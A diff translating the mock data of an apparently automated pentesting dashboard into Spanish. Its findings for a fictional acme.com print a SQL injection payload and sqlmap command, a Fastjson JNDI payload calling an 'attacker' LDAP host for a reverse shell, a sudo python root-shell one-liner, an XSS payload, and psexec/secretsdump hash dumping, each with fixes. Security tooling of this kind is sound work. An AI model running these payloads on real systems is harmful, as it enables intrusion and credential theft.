@@ -54,9 +54,9 @@ export const tasks: Task[] = [
   {
     id: "t-acme-web",
     category_id: 1,
-    category_name: "External Assessment",
-    description: "Acme External Penetration of Website and Backend (acme.com)",
-    goal: "Obtain acme.com admin privileges and verify access to user sensitive data.",
+    category_name: "Evaluación externa",
+    description: "Pentest externo del sitio web y el backend de Acme (acme.com)",
+    goal: "Obtener privilegios de administrador en acme.com y verificar el acceso a datos sensibles de usuarios.",
     status: "running",
     created_at: T("2026-07-24T09:12:00Z"),
     created_unix: 1785489120,
@@ -80,9 +80,9 @@ export const tasks: Task[] = [
   {
     id: "t-acme-api",
     category_id: 2,
-    category_name: "API Special Project",
-    description: "api.acme.com Privilege Escalation and Injection Testing",
-    goal: "Assess IDOR and injection risks of api.acme.com order/user endpoints.",
+    category_name: "Proyecto especial de API",
+    description: "api.acme.com: pruebas de escalada de privilegios e inyección",
+    goal: "Evaluar riesgos de IDOR e inyección en los endpoints de pedidos/usuarios de api.acme.com.",
     status: "running",
     created_at: T("2026-07-25T14:05:00Z"),
     created_unix: 1785592500,
@@ -106,9 +106,9 @@ export const tasks: Task[] = [
   {
     id: "t-shop-pay",
     category_id: 2,
-    category_name: "API Special Project",
-    description: "shop.acme.com Payment and Order Flow",
-    goal: "Assess privilege, amount tampering, and race condition risks in payment and order APIs.",
+    category_name: "Proyecto especial de API",
+    description: "shop.acme.com: flujo de pagos y pedidos",
+    goal: "Evaluar riesgos de privilegios, manipulación de montos y condiciones de carrera en las API de pagos y pedidos.",
     status: "paused",
     created_at: T("2026-07-22T08:30:00Z"),
     created_unix: 1785313800,
@@ -131,9 +131,9 @@ export const tasks: Task[] = [
   {
     id: "t-vpn-edge",
     category_id: 1,
-    category_name: "External Assessment",
-    description: "External Exposure Surface Recon (VPN / Edge Services)",
-    goal: "Identify exploitable external services exposed by acme.com.",
+    category_name: "Evaluación externa",
+    description: "Reconocimiento de la superficie expuesta (VPN / servicios de borde)",
+    goal: "Identificar servicios externos explotables expuestos por acme.com.",
     status: "done",
     created_at: T("2026-07-18T08:00:00Z"),
     created_unix: 1784966400,
@@ -160,14 +160,14 @@ export const tasks: Task[] = [
 export const taskCategories: TaskCategory[] = [
   {
     id: 1,
-    name: "External Assessment",
+    name: "Evaluación externa",
     task_count: 2,
     created_at: T("2026-07-18T08:00:00Z"),
     updated_at: T("2026-07-25T08:00:00Z"),
   },
   {
     id: 2,
-    name: "API Special Project",
+    name: "Proyecto especial de API",
     task_count: 2,
     created_at: T("2026-07-19T08:00:00Z"),
     updated_at: T("2026-07-24T08:00:00Z"),
@@ -177,17 +177,17 @@ export const taskCategories: TaskCategory[] = [
 export const taskTemplates: TaskTemplate[] = [
   {
     id: 1,
-    name: "External Web Penetration",
-    description: "Perform black-box penetration testing on the target's internet exposure, covering sites, APIs, and common admin entry points.",
-    goal: "Identify and validate security issues that could lead to unauthorized access, sensitive data leakage, or server compromise.",
+    name: "Pentest web externo",
+    description: "Hacer pruebas de penetración de caja negra sobre lo que el objetivo expone a internet: sitios, API y entradas de administración habituales.",
+    goal: "Identificar y validar problemas de seguridad que puedan llevar a acceso no autorizado, fuga de datos sensibles o compromiso del servidor.",
     created_at: T("2026-07-20T08:00:00Z"),
     updated_at: T("2026-07-25T08:00:00Z"),
   },
   {
     id: 2,
-    name: "API Privilege escalation assessment",
-    description: "Conduct targeted testing of authentication, object-level authorization, and role boundaries for the target API.",
-    goal: "Verify presence of IDOR, horizontal and vertical privilege escalation, and bulk data access risks.",
+    name: "Evaluación de escalada de privilegios en la API",
+    description: "Probar de forma dirigida la autenticación, la autorización a nivel de objeto y los límites de rol de la API objetivo.",
+    goal: "Verificar la presencia de IDOR, escalada de privilegios horizontal y vertical, y riesgos de acceso masivo a datos.",
     created_at: T("2026-07-19T08:00:00Z"),
     updated_at: T("2026-07-24T08:00:00Z"),
   },
@@ -245,7 +245,7 @@ export const companies: Company[] = [
     logo: "",
     asset_count: 18,
     scope: [
-      { id: 1, company_id: 1, kind: "domain", domain: "acme.com", raw: "acme.com", reason: "Primary domain" },
+      { id: 1, company_id: 1, kind: "domain", domain: "acme.com", raw: "acme.com", reason: "Dominio principal" },
       { id: 2, company_id: 1, kind: "cidr", net: "203.0.113.0/24", raw: "203.0.113.0/24" },
       { id: 3, company_id: 1, kind: "ip", net: "198.51.100.20", raw: "198.51.100.20" },
     ],
@@ -260,7 +260,7 @@ export const assets: Asset[] = [
     task_ids: [1],
     domain: "acme.com",
     root_domain: "acme.com",
-    icp: "Beijing ICP License 2021xxxx",
+    icp: "Registro ICP de Beijing 2021xxxx",
     record_type: "A",
     record_value: ["203.0.113.10"],
     last_seen: T("2026-07-26T02:00:00Z"),
@@ -385,11 +385,11 @@ export const assets: Asset[] = [
     company_id: 1,
     task_ids: [1],
     url: "https://www.acme.com",
-    app_name: "Acme Official website",
+    app_name: "Sitio oficial de Acme",
     category: "corp",
     status_code: 200,
     content_length: 48213,
-    page_title: "Acme Corp: Corporate website",
+    page_title: "Acme Corp: sitio web corporativo",
     technologies: ["Nginx", "React", "Cloudflare"],
     favicon_mmh3: "-1580860059",
     last_seen: T("2026-07-26T02:08:00Z"),
@@ -400,11 +400,11 @@ export const assets: Asset[] = [
     company_id: 1,
     task_ids: [1],
     url: "https://admin.acme.com",
-    app_name: "Admin dashboard",
+    app_name: "Panel de administración",
     category: "admin",
     status_code: 200,
     content_length: 12044,
-    page_title: "Acme Admin Log in",
+    page_title: "Inicio de sesión del panel de Acme",
     technologies: ["Nginx", "Vue", "Element-UI"],
     last_seen: T("2026-07-26T02:09:00Z"),
   },
@@ -414,7 +414,7 @@ export const assets: Asset[] = [
     company_id: 1,
     task_ids: [2],
     url: "https://api.acme.com",
-    app_name: "REST API",
+    app_name: "API REST",
     category: "api",
     status_code: 401,
     content_length: 45,
@@ -548,7 +548,7 @@ export const assets: Asset[] = [
     category: "ci",
     status_code: 200,
     content_length: 14200,
-    page_title: "Jenkins Dashboard",
+    page_title: "Panel de Jenkins",
     technologies: ["Jenkins", "Java"],
     last_seen: T("2026-07-25T21:35:00Z"),
   },
@@ -588,17 +588,17 @@ export const findings: Finding[] = [
   {
     id: "f-1",
     assets: [assetRef(18)],
-    vulnclass: "SQL Injection",
-    name: "Official site search API error-based SQL injection",
+    vulnclass: "Inyección SQL",
+    name: "Inyección SQL basada en errores en la API de búsqueda del sitio oficial",
     severity: "high",
     status: "pending",
     report:
       '## Vulnerability Overview\n\n`www.acme.com/search`: the `q` parameter is vulnerable to error-based MSSQL SQL injection (exposes DB version, schema, and data).\n\n## Impact\n\n- Readable `acme_prod` Database table schema and user/order data\n- Error messages aid rapid exploit construction, high risk\n\n## Reproduction Steps\n\n1. Trigger error injection:\n\n```\nGET /search?q=1\' AND 1=CONVERT(int,@@version)--\n```\n\n2. Response echoes MSSQL version error, confirming injectability\n3. Further enumerate libraries: `sqlmap -u "https://www.acme.com/search?q=1" --dbs`\n\n## Fix recommendation\n\n- Switch entirely to parameterized queries / prepared statements, eliminate string concatenation\n- Disable detailed error messages in production\n- Use least-privilege database accounts, disable unnecessary ones `xp_cmdshell` Including dangerous extensions\n',
-    summary: "www.acme.com/search q Parameter causes error-based SQL injection",
-    evidence: "GET /search?q=1' AND 1=CONVERT(int,@@version)-- → Returns MSSQL version error, reveals database structure.",
+    summary: "www.acme.com/search: el parámetro q causa una inyección SQL basada en errores",
+    evidence: "GET /search?q=1' AND 1=CONVERT(int,@@version)-- → Devuelve un error de versión de MSSQL y revela la estructura de la base de datos.",
     intent_id: "i-2",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-26T01:20:00Z"),
   },
   {
@@ -607,35 +607,35 @@ export const findings: Finding[] = [
     vulnclass: "IDOR",
     severity: "high",
     status: "pending",
-    summary: "api.acme.com/v1/orders?id= Can read others' orders without authorization",
-    evidence: "Changing id=1001 to id=1002 returns another user's order (including address and phone) without ownership checks.",
+    summary: "api.acme.com/v1/orders?id= permite leer pedidos de otros sin autorización",
+    evidence: "Cambiar id=1001 por id=1002 devuelve el pedido de otro usuario (con dirección y teléfono) sin comprobar la propiedad.",
     intent_id: "i-5",
     task_id: "t-acme-api",
-    task_description: "api.acme.com Privilege Escalation and Injection Testing",
+    task_description: "api.acme.com: pruebas de escalada de privilegios e inyección",
     ts: T("2026-07-26T02:44:00Z"),
   },
   {
     id: "f-3",
     assets: [assetRef(3)],
-    vulnclass: "Weak JWT",
+    vulnclass: "JWT débil",
     severity: "high",
     status: "pending",
-    summary: "API JWT Uses weak keys, can be brute-forced offline to forge",
-    evidence: "HS256, Key 'secret' cracked in 5 seconds by john → Can forge arbitrary sub-privilege escalation.",
+    summary: "La API usa JWT con claves débiles que se pueden falsificar por fuerza bruta offline",
+    evidence: "HS256; la clave 'secret' se descifró en 5 segundos con john → se puede falsificar cualquier 'sub' y escalar privilegios.",
     task_id: "t-acme-api",
-    task_description: "api.acme.com Privilege Escalation and Injection Testing",
+    task_description: "api.acme.com: pruebas de escalada de privilegios e inyección",
     ts: T("2026-07-26T03:02:00Z"),
   },
   {
     id: "f-4",
     assets: [assetRef(18)],
-    vulnclass: "Reflected XSS",
+    vulnclass: "XSS reflejado",
     severity: "medium",
     status: "pending",
-    summary: "Search page does not escape q parameter, reflected XSS XSS",
-    evidence: "q=<script>alert(document.domain)</script> Echoes raw input in result title.",
+    summary: "La página de búsqueda no escapa el parámetro q: XSS reflejado",
+    evidence: "q=<script>alert(document.domain)</script> refleja la entrada sin procesar en el título del resultado.",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T22:10:00Z"),
   },
   {
@@ -644,142 +644,142 @@ export const findings: Finding[] = [
     vulnclass: "Exposed .git",
     severity: "medium",
     status: "pending",
-    summary: "www.acme.com Exposes .git directory, source code can be recovered",
-    evidence: "GET /.git/HEAD → 200; git-dumper Reveals backend source code and database connection string comments.",
+    summary: "www.acme.com expone el directorio .git y se puede recuperar el código fuente",
+    evidence: "GET /.git/HEAD → 200; con git-dumper se obtiene el código fuente del backend y comentarios con la cadena de conexión a la base de datos.",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T20:30:00Z"),
   },
   {
     id: "f-6",
     assets: [assetRef(17)],
-    vulnclass: "Default Credentials",
+    vulnclass: "Credenciales por defecto",
     severity: "high",
     status: "pending",
-    summary: "admin.acme.com Backend default password admin/admin123",
-    evidence: "Login successful, access admin panel to manage users and orders.",
+    summary: "admin.acme.com: contraseña por defecto del backend admin/admin123",
+    evidence: "Inicio de sesión exitoso; se accede al panel de administración para gestionar usuarios y pedidos.",
     intent_id: "i-3",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-26T03:50:00Z"),
   },
   {
     id: "f-7",
     assets: [assetRef(17)],
-    vulnclass: "Open Redirect",
+    vulnclass: "Redirección abierta",
     severity: "low",
     status: "pending",
-    summary: "After login, 'next' parameter allows arbitrary redirects",
-    evidence: "/login?next=https://evil.example After login, 302 redirects to external site.",
+    summary: "Tras el inicio de sesión, el parámetro 'next' permite redirecciones arbitrarias",
+    evidence: "/login?next=https://evil.example: después del inicio de sesión, un 302 redirige a un sitio externo.",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T19:12:00Z"),
   },
   {
     id: "f-8",
     assets: [assetRef(17)],
-    vulnclass: "Missing Rate Limit",
+    vulnclass: "Sin límite de intentos",
     severity: "medium",
     status: "pending",
-    summary: "Login API lacks rate limiting, vulnerable to brute-force",
-    evidence: "1000 No lockout per minute, no captcha.",
+    summary: "La API de inicio de sesión no tiene límite de intentos y es vulnerable a fuerza bruta",
+    evidence: "1000 intentos por minuto sin bloqueo ni captcha.",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T18:40:00Z"),
   },
   {
     id: "f-9",
     assets: [assetRef(16)],
-    vulnclass: "Verbose Error",
+    vulnclass: "Error detallado",
     severity: "low",
     status: "pending",
-    summary: "API 500 Returns stack trace, leaking path and framework version",
-    evidence: "Triggers 500 error returning Node.js stack, exposing absolute paths and dependency versions.",
+    summary: "La API devuelve el seguimiento de la pila en los 500 y filtra la ruta y la versión del framework",
+    evidence: "Un error 500 devuelve la pila de Node.js y expone rutas absolutas y versiones de dependencias.",
     task_id: "t-acme-api",
-    task_description: "api.acme.com Privilege Escalation and Injection Testing",
+    task_description: "api.acme.com: pruebas de escalada de privilegios e inyección",
     ts: T("2026-07-25T23:05:00Z"),
   },
   {
     id: "f-10",
     assets: [assetRef(4)],
-    vulnclass: "Outdated Component",
+    vulnclass: "Componente desactualizado",
     severity: "medium",
     status: "pending",
-    summary: "shop Uses outdated component with known RCE vulnerability",
-    evidence: "Fingerprint identifies component v2.3.1, associated with CVE-2024-xxxx deserialization issue RCE.",
+    summary: "shop usa un componente desactualizado con una vulnerabilidad RCE conocida",
+    evidence: "La huella identifica el componente v2.3.1, asociado al problema de deserialización RCE CVE-2024-xxxx.",
     task_id: "t-shop-pay",
-    task_description: "shop.acme.com Payment and Order Flow",
+    task_description: "shop.acme.com: flujo de pagos y pedidos",
     ts: T("2026-07-23T15:00:00Z"),
   },
   // ── Hallazgos de alto riesgo en la cadena de penetración red externa→red interna (tarea activa) ──
   {
     id: "f-11",
-    vulnclass: "Hardcoded Credentials",
+    vulnclass: "Credenciales embebidas",
     severity: "high",
     status: "pending",
-    summary: "Source code leaks hard-coded database credentials sa/Acme@2021",
-    evidence: "git-dumper Reconstructed www.acme.com/.git to obtain config.php containing plaintext DB password, later confirmed reusable within internal network.",
+    summary: "El código fuente filtra credenciales de base de datos embebidas sa/Acme@2021",
+    evidence: "Con git-dumper se reconstruyó www.acme.com/.git y se obtuvo config.php con la contraseña de la base de datos en texto plano; luego se confirmó que se reutiliza dentro de la red interna.",
     intent_id: "ig",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T20:36:00Z"),
   },
   {
     id: "f-12",
     assets: [assetRef(4)],
-    vulnclass: "Deserialization RCE",
-    name: "shop E-commerce Fastjson deserialization remote code execution",
+    vulnclass: "RCE por deserialización",
+    name: "shop: ejecución remota de código por deserialización de Fastjson en el comercio electrónico",
     severity: "critical",
     status: "confirmed",
     report:
       '## Vulnerability Overview\n\nThe `/api/import` endpoint of `shop.acme.com` parses user-controlled JSON using **Fastjson 1.2.24** without enabling `safeMode`. By specifying an arbitrary class with `@type`, an attacker can trigger **JNDI injection → remote command execution**.\n\n## Impact\n\n- An unauthenticated attacker can execute arbitrary commands on the DMZ web server (`www-data@dmz-web01`).\n- When combined with subsequent privilege escalation, this can serve as a foothold for moving laterally into the internal network.\n\n## Reproduction Steps\n\n1. Craft a JNDI payload:\n\n```json\n{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}\n```\n\n2. Send a `POST /api/import` request with `Content-Type: application/json`.\n3. The target performs a DNS lookup to your controlled server, allowing you to obtain a reverse shell.\n\n## Remediation Recommendations\n\n- Upgrade Fastjson to **1.2.83+** and enable `safeMode`.\n- Add authentication and source validation to the `/api/import` endpoint.\n- Apply egress filtering: block business servers from initiating outbound LDAP/RMI connections.',
-    summary: "shop.acme.com Fastjson 1.2.24 Deserialization remote code execution",
+    summary: "shop.acme.com: ejecución remota de código por deserialización de Fastjson 1.2.24",
     evidence:
-      "POST /api/import Submit JNDI payload (@type:JdbcRowSetImpl)→ Callback to dnslog and achieve reverse shell shell (www-data@dmz-web01).",
+      "POST /api/import con una carga JNDI (@type:JdbcRowSetImpl) → callback a dnslog y se obtiene una shell inversa (www-data@dmz-web01).",
     intent_id: "i7",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T15:40:00Z"),
   },
   {
     id: "f-13",
     assets: [assetRef(19)],
-    vulnclass: "Privilege Escalation",
+    vulnclass: "Escalada de privilegios",
     severity: "high",
     status: "pending",
-    summary: "DMZ Misconfigured sudo NOPASSWD allows local privilege escalation root",
+    summary: "DMZ: un sudo NOPASSWD mal configurado permite escalar privilegios localmente a root",
     evidence:
-      "sudo -l Display (ALL) NOPASSWD: /usr/bin/python3 → sudo python3 -c 'os.setuid(0);os.system(\"/bin/sh\")' Directly take root.",
+      "sudo -l muestra (ALL) NOPASSWD: /usr/bin/python3 → sudo python3 -c 'os.setuid(0);os.system(\"/bin/sh\")' obtiene root directamente.",
     intent_id: "i8",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T16:20:00Z"),
   },
   {
     id: "f-14",
     assets: [assetRef(19), assetRef(21)],
-    vulnclass: "Network Segmentation",
+    vulnclass: "Segmentación de red",
     severity: "medium",
     status: "pending",
-    summary: "DMZ Host with dual NICs directly connected to internal network, bypassing perimeter isolation",
-    evidence: "dmz-web01 Second NIC on 10.10.10.0/24 allows DMZ to reach domain controller/file server/Jenkins, crossing network segmentation.",
+    summary: "Un host de la DMZ con dos tarjetas de red conectado directamente a la red interna, saltándose el aislamiento perimetral",
+    evidence: "dmz-web01 tiene una segunda tarjeta en 10.10.10.0/24 que permite que la DMZ alcance el controlador de dominio, el servidor de archivos y Jenkins, cruzando la segmentación de red.",
     intent_id: "i9",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T21:00:00Z"),
   },
   {
     id: "f-15",
     assets: [assetRef(26)],
-    vulnclass: "Unauthenticated RCE",
+    vulnclass: "RCE sin autenticación",
     severity: "high",
     status: "pending",
-    summary: "Internal Jenkins unauthenticated Script Console remote code execution",
+    summary: "Jenkins interno: ejecución remota de código en la consola de scripts sin autenticación",
     evidence:
-      "GET /script Execution without login required Groovy: 'whoami'.execute().text → SYSTEM; Export domain accounts from credential store acme\\svc_deploy.",
+      "GET /script ejecuta Groovy sin iniciar sesión: 'whoami'.execute().text → SYSTEM; exporta cuentas de dominio del almacén de credenciales acme\\svc_deploy.",
     intent_id: "i11",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T21:50:00Z"),
   },
   {
@@ -788,28 +788,28 @@ export const findings: Finding[] = [
     vulnclass: "Kerberoasting",
     severity: "high",
     status: "pending",
-    summary: "Domain service account svc_sql vulnerable to Kerberoasting and weak password",
-    evidence: "GetUserSPNs Request svc_sql TGS, crack offline with hashcat -m 13100 Sql@2020, This account belongs to SQL admin group.",
+    summary: "La cuenta de servicio de dominio svc_sql es vulnerable a Kerberoasting y tiene una contraseña débil",
+    evidence: "GetUserSPNs pide el TGS de svc_sql y se descifra offline con hashcat -m 13100: Sql@2020; esta cuenta pertenece al grupo de administradores de SQL.",
     intent_id: "i12",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-25T23:20:00Z"),
   },
   {
     id: "f-17",
     assets: [assetRef(20)],
-    vulnclass: "Domain Compromise",
-    name: "Full control of internal domain controller DC01 (Domain Admin)",
+    vulnclass: "Compromiso del dominio",
+    name: "Control total del controlador de dominio interno DC01 (administrador de dominio)",
     severity: "critical",
     status: "confirmed",
     report:
-      "## Vulnerability Overview\n\nExternal Fastjson RCE from internet pivots to DMZ, then use sudo privilege escalation, dual-NIC bypass, and unauthenticated Jenkins RCE to obtain domain account `svc_deploy`; External Fastjson RCE chain yields sudo escalation, dual-NIC bypass, and unauthorized Jenkins RCE, compromising domain admin account 'svc_deploy' and full control of DC01 **DC01**.\n\n## Impact\n\n- Obtained domain admin rights; can control all hosts and accounts\n- `secretsdump` Export all domain NTLM hashes (including `krbtgt`), Can forge golden tickets for long-term persistence\n- Internal target achieved\n\n## Reproduction Steps\n\n1. Using `svc_deploy` Log in and export hashes:\n\n```\npsexec.py acme/svc_deploy@10.10.10.10\nsecretsdump.py acme/svc_deploy@10.10.10.10\n```\n\n2. Gained SYSTEM rights on DC01; exported all domain hashes\n\n## Fix recommendation\n\n- Consolidated service account permissions, removed from Domain Admins, enforced tiered management (tiering)\n- Reset twice consecutively `krbtgt`, Rotated service account strong passwords\n- Fixed DMZ→Internal network perimeter isolation and mentioned RCE/privilege-escalation chain\n",
-    summary: "Compromised domain controller DC01 (Domain Admin); internal target achieved",
+      "## Resumen de la vulnerabilidad\n\nUn RCE externo de Fastjson desde internet salta a la DMZ; luego, con escalada de privilegios por sudo, el salto por doble tarjeta de red y el RCE de Jenkins sin autenticación, se obtiene la cuenta de dominio `svc_deploy`, que pertenece a los administradores de dominio, y el control total de **DC01**.\n\n## Impacto\n\n- Se obtuvieron privilegios de administrador de dominio; se pueden controlar todos los hosts y cuentas\n- `secretsdump` exporta todos los hashes NTLM del dominio (incluido `krbtgt`), lo que permite falsificar tickets dorados para persistir\n- Objetivo interno alcanzado\n\n## Pasos de reproducción\n\n1. Con `svc_deploy` iniciar sesión y exportar los hashes:\n\n```\npsexec.py acme/svc_deploy@10.10.10.10\nsecretsdump.py acme/svc_deploy@10.10.10.10\n```\n\n2. Se obtuvo SYSTEM en DC01 y se exportaron todos los hashes del dominio\n\n## Recomendación de corrección\n\n- Consolidar los permisos de la cuenta de servicio, quitarla de los administradores de dominio y aplicar gestión por niveles (tiering)\n- Restablecer dos veces seguidas `krbtgt` y rotar las contraseñas fuertes de las cuentas de servicio\n- Corregir el aislamiento perimetral DMZ→red interna y la cadena de RCE/escalada de privilegios mencionada",
+    summary: "Controlador de dominio DC01 comprometido (administrador de dominio); objetivo interno alcanzado",
     evidence:
-      "svc_deploy Member of Domain Admins; psexec.py used to log into DC01 as SYSTEM; secretsdump exported all NTLM hashes (including krbtgt), achieving target control.",
+      "svc_deploy es miembro de los administradores de dominio; se usó psexec.py para entrar en DC01 como SYSTEM; secretsdump exportó todos los hashes NTLM (incluido krbtgt) y se logró el control del objetivo.",
     intent_id: "i13",
     task_id: "t-acme-web",
-    task_description: "Acme External Penetration of Website and Backend",
+    task_description: "Pentest externo del sitio web y el backend de Acme",
     ts: T("2026-07-26T00:20:00Z"),
   },
 ];
@@ -826,7 +826,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "root",
       type: "fact",
-      payload: P({ summary: "Root: acme.com external network→Deep internal network penetration" }),
+      payload: P({ summary: "Raíz: red externa de acme.com → penetración profunda en la red interna" }),
       priority: 0,
       state: "origin",
       origin: "system",
@@ -838,7 +838,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g1",
       type: "goal",
-      payload: P({ text: "Obtain admin access to acme.com backend" }),
+      payload: P({ text: "Obtener acceso de administrador al backend de acme.com" }),
       priority: 9,
       state: "met",
       origin: "goals",
@@ -847,7 +847,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g2",
       type: "goal",
-      payload: P({ text: "Read users' sensitive data" }),
+      payload: P({ text: "Leer datos sensibles de los usuarios" }),
       priority: 8,
       state: "open",
       origin: "goals",
@@ -856,7 +856,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g3",
       type: "goal",
-      payload: P({ text: "Penetrated DMZ from external network to establish foothold inside" }),
+      payload: P({ text: "Se penetró la DMZ desde la red externa y se estableció un punto de apoyo interno" }),
       priority: 9,
       state: "met",
       origin: "goals",
@@ -865,7 +865,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g4",
       type: "goal",
-      payload: P({ text: "Lateral movement inside network; compromised internal domain controller DC01" }),
+      payload: P({ text: "Movimiento lateral dentro de la red; se comprometió el controlador de dominio interno DC01" }),
       priority: 10,
       state: "met",
       origin: "goals",
@@ -876,7 +876,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i1",
       type: "intent",
-      payload: P({ summary: "acme.com Subdomain enumeration and port scanning" }),
+      payload: P({ summary: "acme.com: enumeración de subdominios y escaneo de puertos" }),
       priority: 6,
       state: "done",
       origin: "planner",
@@ -885,7 +885,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i2",
       type: "intent",
-      payload: P({ summary: "admin Backend default/weak password testing" }),
+      payload: P({ summary: "admin: prueba de contraseñas por defecto/débiles del backend" }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -894,7 +894,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i3",
       type: "intent",
-      payload: P({ summary: "Enumerated backend features and user data APIs" }),
+      payload: P({ summary: "Se enumeraron funciones del backend y API de datos de usuarios" }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -903,7 +903,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i4",
       type: "intent",
-      payload: P({ summary: "www.acme.com/search Page SQL injection detection" }),
+      payload: P({ summary: "www.acme.com/search: detección de inyección SQL en la página" }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -912,7 +912,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i5",
       type: "intent",
-      payload: P({ summary: "api.acme.com Order API IDOR test" }),
+      payload: P({ summary: "api.acme.com: prueba de IDOR en la API de pedidos" }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -921,7 +921,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "ig",
       type: "intent",
-      payload: P({ summary: "www.acme.com .git Source code leak and hard-coded credential extraction" }),
+      payload: P({ summary: "www.acme.com .git: fuga de código fuente y extracción de credenciales embebidas" }),
       priority: 7,
       state: "done",
       origin: "planner",
@@ -932,7 +932,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i6",
       type: "intent",
-      payload: P({ summary: "shop.acme.com Component fingerprinting and CVE mapping" }),
+      payload: P({ summary: "shop.acme.com: huella de componentes y mapeo de CVE" }),
       priority: 7,
       state: "done",
       origin: "planner",
@@ -941,7 +941,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i7",
       type: "intent",
-      payload: P({ summary: "Trigger shop deserialization RCE; get reverse shell shell" }),
+      payload: P({ summary: "Disparar el RCE por deserialización de shop; obtener una shell inversa" }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -950,7 +950,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i8",
       type: "intent",
-      payload: P({ summary: "DMZ Foothold local info gathering and privilege escalation to root" }),
+      payload: P({ summary: "DMZ: recolección de información local del punto de apoyo y escalada de privilegios a root" }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -961,7 +961,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i9",
       type: "intent",
-      payload: P({ summary: "Using foothold as pivot for internal host discovery" }),
+      payload: P({ summary: "Usar el punto de apoyo como pivote para descubrir hosts internos" }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -970,7 +970,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i10",
       type: "intent",
-      payload: P({ summary: "Internal credential reuse and password spraying" }),
+      payload: P({ summary: "Reutilización de credenciales internas y rociado de contraseñas" }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -979,7 +979,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i11",
       type: "intent",
-      payload: P({ summary: "Unauthenticated Groovy script execution in internal Jenkins(RCE)" }),
+      payload: P({ summary: "Ejecución de scripts Groovy sin autenticación en el Jenkins interno (RCE)" }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -988,7 +988,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i12",
       type: "intent",
-      payload: P({ summary: "Kerberoasting domain service accounts and offline cracking" }),
+      payload: P({ summary: "Kerberoasting de cuentas de servicio del dominio y descifrado offline" }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -997,7 +997,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i13",
       type: "intent",
-      payload: P({ summary: "Log in with domain admin credentials and control domain controller DC01" }),
+      payload: P({ summary: "Iniciar sesión con credenciales de administrador de dominio y controlar el controlador de dominio DC01" }),
       priority: 10,
       state: "done",
       origin: "planner",
@@ -1008,7 +1008,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa1",
       type: "fact",
-      payload: P({ summary: "Discovered subdomain admin.acme.com (Element-UI backend)" }),
+      payload: P({ summary: "Se descubrió el subdominio admin.acme.com (backend Element-UI)" }),
       priority: 0,
       state: "open",
       origin: "work#1",
@@ -1017,7 +1017,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa2",
       type: "fact",
-      payload: P({ summary: "search Page “q” parameter is an error-based injection point(MSSQL)" }),
